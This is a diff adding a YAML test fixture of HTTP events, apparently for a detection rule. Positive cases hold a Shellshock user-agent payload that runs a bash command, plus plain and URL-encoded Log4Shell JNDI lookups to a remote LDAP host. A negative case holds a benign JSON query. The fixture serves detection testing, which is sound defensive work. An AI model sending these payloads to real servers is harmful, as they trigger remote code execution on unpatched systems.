@@ -1,0 +1,10 @@
+positive:
+  - name: Shellshock in the user agent
+    event: {category: http, details: {url: /cgi-bin/status, user_agent: "() { :; }; /bin/bash -c 'id'"}}
+  - name: Log4Shell in the user agent
+    event: {category: http, details: {url: /, user_agent: "${jndi:ldap://198.51.100.7:1389/a}"}}
+  - name: encoded Log4Shell in the URI
+    event: {category: http, details: {url: "/api?q=%24%7Bjndi:ldap://x/a%7D"}}
+negative:
+  - name: braces in a JSON query parameter
+    event: {category: http, details: {url: "/api?filter={\"a\":1}", user_agent: "Mozilla/5.0"}}
